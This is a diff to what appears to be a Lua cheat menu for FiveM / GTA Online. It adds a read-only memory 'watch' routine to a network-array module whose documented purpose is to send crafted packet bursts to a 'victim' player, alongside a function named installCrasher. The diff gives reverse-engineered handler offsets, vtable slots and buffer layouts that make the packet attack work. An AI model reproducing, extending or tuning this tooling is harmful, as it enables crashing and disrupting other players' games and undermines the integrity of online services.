@@ -54274,13 +54274,15 @@ Menu.__vgd_installCrasher = installCrasher
 -- sends the nine-byte frame above.
 --
 -- Handler layout on b3889: m_count u16 at +0xF6, m_numElementsInUse u8 at
--- +0xF8, m_elementSize u8 at +0xF9, m_array u64 at +0x108. Virtual calls go
--- through [handler] (vtable) + delta + slot offset, where delta is read from
--- gta-net-five+0x1A15B0 (8 on builds >= 2060, 0 before): IsElementEmpty 344,
--- WriteElement 432, ReadElement 440, GetCurrentElementSizeInBits 456.
--- WriteElement takes the game's 0x20-byte datBitBuffer: +0x00 data pointer,
--- +0x08 bit offset, +0x0C bit capacity, +0x14 bits written, +0x1C read flag
--- (0 for the sender's write buffer, 1 for the receive buffer).
+-- +0xF8, m_array u64 at +0x108. Live probe: count=50, use=50 on both arrays,
+-- +0xF9 reads 0 (not an element size), and m_array holds null pointers while
+-- every element is empty. Virtual calls go through [handler] (vtable) + delta
+-- + slot offset, where delta is read from gta-net-five+0x1A15B0 (8 on builds
+-- >= 2060, 0 before): IsElementEmpty 344, WriteElement 432, ReadElement 440,
+-- GetCurrentElementSizeInBits 456. WriteElement takes the game's 0x20-byte
+-- datBitBuffer: +0x00 data pointer, +0x08 bit offset, +0x0C bit capacity,
+-- +0x14 bits written, +0x1C read flag (0 for the sender's write buffer, 1 for
+-- the receive buffer).
 --
 -- NETC.inspect is read-only: it resolves the live handler, logs its fields,
 -- asks IsElementEmpty per slot and serialises the first non-empty elements
@@ -54288,7 +54290,10 @@ Menu.__vgd_installCrasher = installCrasher
 -- body and raw element object can be read back as hex. It never writes game
 -- state and never installs a hook. NETC.start runs it before a burst and
 -- clamps the element range to the live m_numElementsInUse, so packets the
--- victim would drop are not sent.
+-- victim would drop are not sent. When the array is empty at click time,
+-- NETC.start arms NETC.watch: a 30 s read-only window that polls
+-- IsElementEmpty and dumps the first non-empty element that appears (throw a
+-- sticky for array 7, or trigger an incident for array 4).
 --
 -- The direct burst path in NETC.start uses the same sender and format, one
 -- packet per 16 ms, capped at 70 per rolling second, 7 profiles x live slots
@@ -54325,7 +54330,9 @@ local NETC = (function()
     local GN_DELTA_RVA = 0x1A15B0
     local HN_COUNT = 0xF6
     local HN_USE = 0xF8
-    local HN_SIZE = 0xF9
+    -- Live b3889 reads 0 at +0xF9 on both handlers; kept only for the header
+    -- line, never used as a size.
+    local HN_F9 = 0xF9
     local HN_ARRAY = 0x108
     local VT_IS_EMPTY = 344
     local VT_WRITE_ELEMENT = 432
@@ -54337,6 +54344,10 @@ local NETC = (function()
     local PROBE_HEX_MAX = 3
     local PROBE_MAX_BYTES = 128
     local PROBE_RAW_BYTES = 0x40
+    local WATCH_MS = 30000
+    local WATCH_TICK = 100
+    local WATCH_POLL = 100
+    local WATCH_MAX = 2
     local GTA_MODULE_NAMES = {
         "GTAProcess.exe",
         "FiveM_b3889_GTAProcess.exe",
@@ -54403,6 +54414,7 @@ local NETC = (function()
     NETC.scratchBuf = nil
     NETC.gtaBase = nil
     NETC.gtaSize = nil
+    NETC.watchRun = 0
 
     local function mem()
         local api = rawget(_G, "Susano")
@@ -54650,6 +54662,12 @@ local NETC = (function()
             return false
         end
         if elemLimit > MAX_ELEM + 1 then elemLimit = MAX_ELEM + 1 end
+        -- Empty at click time means the target element has to be created
+        -- after the click (throw a sticky, trigger an incident). Arm the
+        -- read-only capture window so the next non-empty element is dumped.
+        if (info.nonEmpty or 0) == 0 then
+            NETC.watch(index, WATCH_MS)
+        end
 
         NETC.runId = (NETC.runId or 0) + 1
         local runId = NETC.runId
@@ -54890,17 +54908,17 @@ local NETC = (function()
         local handler = info.handler
         local count = read_u16(handler + HN_COUNT)
         local use = read_u8(handler + HN_USE)
-        local elemSize = read_u8(handler + HN_SIZE)
+        local f9 = read_u8(handler + HN_F9)
         local arr = read_u64(handler + HN_ARRAY)
         local sEmpty = function_ptr(info, VT_IS_EMPTY)
         local sWrite = function_ptr(info, VT_WRITE_ELEMENT)
         local sBits = function_ptr(info, VT_GET_BITS)
-        O.log("net: arr%d h=%x vt=%x d=%d c=%d u=%d es=%d arr=%x s=%x/%x/%x",
+        O.log("net: arr%d h=%x vt=%x d=%d c=%d u=%d f9=%d arr=%x s=%x/%x/%x",
             index, handler, info.vt, info.delta,
-            count or 0, use or 0, elemSize or 0, arr or 0,
+            count or 0, use or 0, f9 or 0, arr or 0,
             sEmpty or 0, sWrite or 0, sBits or 0)
         if type(count) ~= "number" or type(use) ~= "number"
-            or type(elemSize) ~= "number" then
+            or type(f9) ~= "number" then
             O.log("net: arr%d header unreadable", index)
             return nil
         end
@@ -54908,7 +54926,7 @@ local NETC = (function()
         if use > count then use = count end
         local out = {
             index = index, handler = handler, vt = info.vt, delta = info.delta,
-            count = count, use = use, elemSize = elemSize, array = arr,
+            count = count, use = use, f9 = f9, array = arr,
             limit = use,
         }
         if not verbose then return out end
@@ -54987,6 +55005,119 @@ local NETC = (function()
 
     function NETC.probe(index)
         return NETC.inspect(index, true) ~= nil
+    end
+
+    -- Read-only capture window. Polls IsElementEmpty at the same cadence the
+    -- game's own ArrayManager_Update walks these slots; when an element turns
+    -- non-empty, WriteElement serialises it into the private scratch buffer
+    -- and the body + raw element object are logged. No send, no state write.
+    function NETC.watch(index, ms)
+        if index ~= 4 and index ~= 7 then
+            O.log("net: invalid lane")
+            return false
+        end
+        local m = mem()
+        if not m or type(m.Call) ~= "function" then
+            O.log("net: watch unavailable")
+            return false
+        end
+        local window = tonumber(ms) or WATCH_MS
+        if window < 1000 then window = 1000 end
+        if window > 60000 then window = 60000 end
+        NETC.watchRun = (NETC.watchRun or 0) + 1
+        local myRun = NETC.watchRun
+        local deadline = GetGameTimer() + window
+        local okThread = pcall(Citizen.CreateThread, function()
+            local seen = {}
+            local found = 0
+            local nextPoll = 0
+            O.log("net: watch arr%d armed %ds", index, math.floor(window / 1000))
+            while NETC.watchRun == myRun and GetGameTimer() < deadline
+                and found < WATCH_MAX do
+                local now = GetGameTimer()
+                if now >= nextPoll then
+                    nextPoll = now + WATCH_POLL
+                    pcall(function()
+                        local info = resolve_handler(index)
+                        if not info then return end
+                        local handler = info.handler
+                        local count = read_u16(handler + HN_COUNT)
+                        local use = read_u8(handler + HN_USE)
+                        if type(count) ~= "number" or type(use) ~= "number" then return end
+                        if count > PROBE_SCAN_MAX then count = PROBE_SCAN_MAX end
+                        if use > count then use = count end
+                        local sEmpty = function_ptr(info, VT_IS_EMPTY)
+                        local sWrite = function_ptr(info, VT_WRITE_ELEMENT)
+                        local sBits = function_ptr(info, VT_GET_BITS)
+                        if not sEmpty or not sWrite then return end
+                        if not ensure_probe_buffers() then return end
+                        local arr = read_u64(handler + HN_ARRAY)
+                        local arrOk = type(arr) == "number" and arr ~= 0 and valid(arr)
+                        for elem = 0, use - 1 do
+                            if not seen[elem] then
+                                local okE, raw = pcall(m.Call, sEmpty, "i:pi", handler, elem)
+                                local isEmpty = true
+                                if okE then
+                                    if type(raw) == "boolean" then
+                                        isEmpty = raw
+                                    elseif type(raw) == "number" then
+                                        isEmpty = (raw & 0xFF) ~= 0
+                                    end
+                                end
+                                if okE and not isEmpty then
+                                    seen[elem] = true
+                                    found = found + 1
+                                    local obj = arrOk and read_u64(arr + elem * 8) or nil
+                                    local bits = -1
+                                    if sBits then
+                                        local okB, b = pcall(m.Call, sBits, "i:pi", handler, elem)
+                                        if okB and type(b) == "number" then
+                                            bits = b & 0xFFFFFFFF
+                                        end
+                                    end
+                                    local writeBits = -1
+                                    local bodyHex = nil
+                                    if write_bitbuf(NETC.probeBuf, NETC.scratchBuf,
+                                        8 * PROBE_MAX_BYTES) then
+                                        local okW = pcall(m.Call, sWrite, "v:ppip",
+                                            handler, NETC.probeBuf, elem, 0)
+                                        if okW then
+                                            local cur = read_u32(NETC.probeBuf + BB_CURBIT)
+                                            if type(cur) == "number" then
+                                                writeBits = cur & 0xFFFFFFFF
+                                                local nbytes = (writeBits >> 3) + 1
+                                                if nbytes < 1 then nbytes = 1 end
+                                                if nbytes > PROBE_MAX_BYTES then
+                                                    nbytes = PROBE_MAX_BYTES
+                                                end
+                                                bodyHex = read_hex(NETC.scratchBuf, nbytes)
+                                            end
+                                        end
+                                    end
+                                    O.log("net: watch arr%d e%d obj=%x gb=%d wb=%d body=%s",
+                                        index, elem, obj or 0, bits, writeBits, bodyHex or "-")
+                                    if type(obj) == "number" and obj ~= 0 and valid(obj) then
+                                        local objHex = read_hex(obj, PROBE_RAW_BYTES)
+                                        if objHex then
+                                            O.log("net: watch arr%d e%d raw=%s", index, elem, objHex)
+                                        end
+                                    end
+                                    if found >= WATCH_MAX then break end
+                                end
+                            end
+                        end
+                    end)
+                end
+                Citizen.Wait(WATCH_TICK)
+            end
+            if NETC.watchRun ~= myRun then return end
+            O.log("net: watch arr%d done found=%d", index, found)
+        end)
+        if not okThread then
+            O.log("net: watch thread failed")
+            return false
+        end
+        return true
     end
 
     local function mutate_packet(get, set)
@@ -55095,6 +55226,7 @@ local NETC = (function()
     end
 
     function NETC.stop()
+        NETC.watchRun = (NETC.watchRun or 0) + 1
         if NETC.hookId ~= nil then
             if NETC.hookStop then return true end
             NETC.hookStop = true
@@ -55218,6 +55350,7 @@ Menu.__vgd_netArrayB = function() return NETC.fire(7) end
 Menu.__vgd_netArrayStop = function() return NETC.stop() end
 Menu.__vgd_netProbe = function(index) return NETC.probe(index or 4) end
 Menu.__vgd_netInspect = function(index) return NETC.inspect(index or 4, true) ~= nil end
+Menu.__vgd_netWatch = function(index, ms) return NETC.watch(index or 4, ms) end
 
 -- ---------------------------------------------------------------------------
 -- EXPLOIT > GROUND (ROW CLEANUP)
